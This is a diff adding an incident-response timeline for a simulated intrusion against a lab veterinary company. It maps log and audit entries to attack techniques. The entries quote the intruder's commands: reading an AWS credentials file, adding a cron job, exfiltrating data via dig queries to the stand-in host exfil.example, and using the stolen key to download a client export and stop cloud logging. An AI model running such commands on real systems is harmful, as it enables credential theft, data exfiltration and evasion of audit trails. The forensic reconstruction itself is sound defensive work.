@@ -1,0 +1,28 @@
+# SIM-2026-012 timeline (UTC), reconstructed from collected/ only
+
+20:59:55.000             AKIDLABSETUP0002 PUT /examplevet-backups                                 [cloud_recording.jsonl:1]  · other key: before the intrusion; not linked
+20:59:55.000             AKIDLABSETUP0002 PUT /examplevet-trail                                   [cloud_recording.jsonl:2]  · other key: before the intrusion; not linked
+20:59:55.000             AKIDLABSETUP0002 PUT /examplevet-backups/exports/clients-2026-10.csv     [cloud_recording.jsonl:3]  · other key: before the intrusion; not linked
+20:59:55.000             AKIDLABSETUP0002 CreateTrail                                             [cloud_recording.jsonl:4]  · other key: before the intrusion; not linked
+20:59:55.000             AKIDLABSETUP0002 StartLogging                                            [cloud_recording.jsonl:5]  · other key: before the intrusion; not linked
+20:59:59.059  T1078      SSH login vetadmin from 127.0.0.77 port 33199, key ED25519 SHA256:fHlRg… [sshd.log:6 + audit (ppid 252)]  · sshd.log has no time: time of the session's first command (upper bound)
+20:59:59.059  T1033      id                                                                       [audit-admin_exec.txt (pid 254, session port 33199)]
+20:59:59.063  T1033      hostname                                                                 [audit-admin_exec.txt (pid 255, session port 33199)]
+20:59:59.063  T1083      ls -a /home/vetadmin                                                     [audit-admin_exec.txt (pid 256, session port 33199)]
+21:00:01.071  T1552.001  cat /home/vetadmin/.aws/credentials                                      [audit-admin_exec.txt (pid 260, session port 33199)]
+21:00:01.071  T1552.001  /usr/bin/cat → /home/vetadmin/.aws/credentials                           [audit-cred_read.txt]
+21:00:03.075  T1053.003  crontab -                                                                [audit-admin_exec.txt (pid 266, session port 33199)]
+21:00:03.079  T1053.003  /usr/bin/crontab → crontabs/vetadmin                                     [audit-cron_file.txt]
+21:00:06.991  T1078      SSH login vetadmin from 127.0.0.77 port 56355, key ED25519 SHA256:fHlRg… [sshd.log:15 + audit (ppid 274)]  · sshd.log has no time: time of the session's first command (upper bound)
+21:00:06.991  T1048.003  dig +short +tries=1 +time=1 @127.0.0.2 636c69656e7473.exfil.example      [audit-admin_exec.txt (pid 276, session port 56355)]
+21:00:07.000  T1048.003  query 636c69656e7473.exfil.example from 127.0.0.1 (label decodes to 'clients') [dns.log:5]  · client = resolver's view; linked to the session by the matching dig command
+21:00:07.000  T1048.003  query 2d323032362d.exfil.example from 127.0.0.1 (label decodes to '-2026-') [dns.log:7]  · client = resolver's view; linked to the session by the matching dig command
+21:00:07.000  T1048.003  query 31302e637376.exfil.example from 127.0.0.1 (label decodes to '10.csv') [dns.log:9]  · client = resolver's view; linked to the session by the matching dig command
+21:00:07.287  T1048.003  dig +short +tries=1 +time=1 @127.0.0.2 2d323032362d.exfil.example        [audit-admin_exec.txt (pid 283, session port 56355)]
+21:00:07.307  T1048.003  dig +short +tries=1 +time=1 @127.0.0.2 31302e637376.exfil.example        [audit-admin_exec.txt (pid 288, session port 56355)]
+21:00:10.000  T1530      AKIDLABEXAMPLE0001 GET /                                                 [cloud_recording.jsonl:6]  · the stolen key (from the credentials file)
+21:00:10.000  T1530      AKIDLABEXAMPLE0001 GET /examplevet-backups                               [cloud_recording.jsonl:7]  · the stolen key (from the credentials file)
+21:00:10.000  T1530      AKIDLABEXAMPLE0001 GET /examplevet-backups/exports/clients-2026-10.csv   [cloud_recording.jsonl:8]  · the stolen key (from the credentials file)
+21:00:13.000  T1685.002  AKIDLABEXAMPLE0001 StopLogging                                           [cloud_recording.jsonl:9]  · the stolen key (from the credentials file)
+
+key in ~vetadmin/.aws/credentials: AKIDLABEXAMPLE0001 → matches 4 cloud calls
